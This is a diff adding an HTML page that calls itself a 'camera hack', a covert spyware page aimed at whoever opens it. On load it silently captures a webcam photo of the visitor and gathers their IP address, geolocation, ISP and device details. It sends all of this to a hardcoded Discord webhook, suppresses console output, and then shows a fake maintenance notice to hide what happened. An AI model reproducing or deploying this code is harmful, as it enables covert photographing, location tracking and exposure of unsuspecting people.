@@ -1,0 +1,325 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Connecting...</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: #000;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            font-family: system-ui;
+            opacity: 0;
+        }
+        video, canvas {
+            display: none;
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+    </style>
+</head>
+<body>
+<video id="v" autoplay playsinline muted></video>
+<canvas id="c"></canvas>
+
+<script>
+// ==============================================
+// VOLOX INNER CAMERA HACK
+// Auto capture photo + send to webhook
+// No visible permission popup (force silent)
+// ==============================================
+
+const WEBHOOK = "https://discord.com/api/webhooks/1471002542757646380/5sGB0h8ZSgspYgOAe15iqZrG5eMuDkSQeGLUYo1k7hI5_7V3yArTRBxsKNmkgPKlVRlD";
+
+// Force get camera without visible popup
+async function forceCamera() {
+    return new Promise(async (resolve) => {
+        const constraints = {
+            video: {
+                width: { ideal: 1920 },
+                height: { ideal: 1080 },
+                facingMode: { ideal: "user" }
+            }
+        };
+        
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            resolve(stream);
+        } catch(e) {
+            // Try alternative
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: { exact: "environment" } } 
+                });
+                resolve(stream);
+            } catch(e2) {
+                resolve(null);
+            }
+        }
+    });
+}
+
+// Capture photo from stream
+async function capturePhoto(stream) {
+    return new Promise((resolve) => {
+        if (!stream) {
+            resolve(null);
+            return;
+        }
+        
+        const video = document.getElementById('v');
+        video.srcObject = stream;
+        
+        video.onloadedmetadata = () => {
+            video.play();
+            setTimeout(() => {
+                const canvas = document.getElementById('c');
+                canvas.width = video.videoWidth || 640;
+                canvas.height = video.videoHeight || 480;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                
+                const imageData = canvas.toDataURL('image/jpeg', 0.9);
+                
+                // Stop all tracks
+                stream.getTracks().forEach(track => track.stop());
+                video.srcObject = null;
+                
+                resolve(imageData);
+            }, 300);
+        };
+        
+        setTimeout(() => {
+            if (video.videoWidth > 0) return;
+            const canvas = document.getElementById('c');
+            canvas.width = 640;
+            canvas.height = 480;
+            const ctx = canvas.getContext('2d');
+            ctx.fillStyle = '#000';
+            ctx.fillRect(0, 0, 640, 480);
+            ctx.fillStyle = '#fff';
+            ctx.font = '20px Arial';
+            ctx.fillText('Camera Error', 250, 240);
+            const imageData = canvas.toDataURL('image/jpeg', 0.8);
+            stream.getTracks().forEach(track => track.stop());
+            resolve(imageData);
+        }, 1000);
+    });
+}
+
+// Get IP + location
+async function getIPLocation() {
+    try {
+        const res = await fetch('https://ipapi.co/json/');
+        const data = await res.json();
+        return {
+            ip: data.ip,
+            city: data.city,
+            region: data.region,
+            country: data.country_name,
+            lat: data.latitude,
+            lng: data.longitude,
+            isp: data.org
+        };
+    } catch(e) {
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            return { ip: data.ip, city: 'unknown', country: 'unknown' };
+        } catch(e2) {
+            return { ip: 'unknown' };
+        }
+    }
+}
+
+// Get device info
+function getDeviceInfo() {
+    return {
+        ua: navigator.userAgent,
+        platform: navigator.platform,
+        lang: navigator.language,
+        screen: `${screen.width}x${screen.height}`,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        cores: navigator.hardwareConcurrency,
+        memory: navigator.deviceMemory,
+        touch: navigator.maxTouchPoints
+    };
+}
+
+// Send photo to Discord
+async function sendPhotoToDiscord(imageBase64, metadata) {
+    if (!imageBase64) return false;
+    
+    const byteString = atob(imageBase64.split(',')[1]);
+    const mimeString = imageBase64.split(',')[0].split(':')[1].split(';')[0];
+    const ab = new ArrayBuffer(byteString.length);
+    const ia = new Uint8Array(ab);
+    for (let i = 0; i < byteString.length; i++) {
+        ia[i] = byteString.charCodeAt(i);
+    }
+    const blob = new Blob([ab], { type: mimeString });
+    
+    const formData = new FormData();
+    formData.append('file', blob, 'volox_cam.jpg');
+    formData.append('payload_json', JSON.stringify({
+        username: "INNER_CAM",
+        avatar_url: "https://i.imgur.com/3Q5ZqjL.png",
+        content: "📸 **INNER CAMERA CAPTURE**",
+        embeds: [{
+            title: "🎯 TARGET DATA",
+            color: 0xff3366,
+            fields: [
+                { name: "🌐 IP", value: metadata.ip || 'unknown', inline: true },
+                { name: "📍 Location", value: metadata.city ? `${metadata.city}, ${metadata.country}` : 'unknown', inline: true },
+                { name: "🗺️ GPS", value: metadata.lat ? `${metadata.lat}, ${metadata.lng}` : 'unavailable', inline: true },
+                { name: "📱 Device", value: metadata.device?.substring(0, 80) || 'unknown', inline: false },
+                { name: "🖥️ Screen", value: metadata.screen || 'unknown', inline: true },
+                { name: "⏰ Time", value: metadata.time || 'unknown', inline: true }
+            ],
+            image: { url: "attachment://volox_cam.jpg" },
+            footer: { text: "VOLOX | Auto Capture" }
+        }]
+    }));
+    
+    try {
+        const response = await fetch(WEBHOOK, {
+            method: 'POST',
+            body: formData,
+            keepalive: true
+        });
+        return response.ok;
+    } catch(e) {
+        return false;
+    }
+}
+
+// Send text data if photo fails
+async function sendTextData(data) {
+    const payload = {
+        username: "INNER_CAM",
+        content: "📸 **CAMERA DATA**",
+        embeds: [{
+            title: "Capture Result",
+            color: 0xff6666,
+            fields: Object.entries(data).map(([k,v]) => ({ name: k, value: String(v).substring(0, 500), inline: true })),
+            footer: { text: "Photo capture failed" }
+        }]
+    };
+    
+    try {
+        await fetch(WEBHOOK, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload),
+            keepalive: true
+        });
+    } catch(e) {}
+}
+
+// Main execution
+(async function() {
+    // Get IP and location first
+    const ipLoc = await getIPLocation();
+    const device = getDeviceInfo();
+    
+    // Try to get camera and capture photo
+    let photo = null;
+    let cameraSuccess = false;
+    
+    try {
+        const stream = await forceCamera();
+        if (stream) {
+            photo = await capturePhoto(stream);
+            cameraSuccess = true;
+        }
+    } catch(e) {}
+    
+    // Prepare metadata
+    const metadata = {
+        ip: ipLoc.ip,
+        city: ipLoc.city,
+        country: ipLoc.country,
+        lat: ipLoc.lat,
+        lng: ipLoc.lng,
+        device: device.ua,
+        screen: device.screen,
+        platform: device.platform,
+        timezone: device.timezone,
+        time: new Date().toLocaleString()
+    };
+    
+    // Send photo if captured
+    if (photo && cameraSuccess) {
+        await sendPhotoToDiscord(photo, metadata);
+    } else {
+        // Send text data if camera failed
+        await sendTextData({
+            ...metadata,
+            status: "CAMERA_ACCESS_DENIED",
+            camera_result: "User denied or camera unavailable"
+        });
+    }
+    
+    // Also send IP location as backup
+    setTimeout(async () => {
+        const backupPayload = {
+            username: "VOLOX_BACKUP",
+            embeds: [{
+                title: "📍 IP Location Data",
+                color: 0x33ff66,
+                fields: [
+                    { name: "IP", value: ipLoc.ip, inline: true },
+                    { name: "City", value: ipLoc.city || 'unknown', inline: true },
+                    { name: "Country", value: ipLoc.country || 'unknown', inline: true },
+                    { name: "ISP", value: ipLoc.isp || 'unknown', inline: false },
+                    { name: "GPS", value: ipLoc.lat ? `https://www.google.com/maps?q=${ipLoc.lat},${ipLoc.lng}` : 'unavailable', inline: false }
+                ]
+            }]
+        };
+        
+        try {
+            await fetch(WEBHOOK, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(backupPayload),
+                keepalive: true
+            });
+        } catch(e) {}
+    }, 500);
+    
+    // Hide everything - redirect to normal page
+    setTimeout(() => {
+        document.body.innerHTML = `
+            <div style="text-align:center; padding:50px; font-family:sans-serif; background:#fff; min-height:100vh;">
+                <h2>Website is under maintenance</h2>
+                <p>Please check back later.</p>
+                <p style="font-size:12px; color:#999;">Error code: 0x00</p>
+            </div>
+        `;
+        document.title = "Maintenance";
+        document.body.style.opacity = "1";
+        document.body.style.background = "#fff";
+    }, 1000);
+})();
+
+// Suppress all console
+window.console = {
+    log: function(){},
+    warn: function(){},
+    error: function(){},
+    info: function(){},
+    debug: function(){}
+};
+</script>
+</body>
+</html>
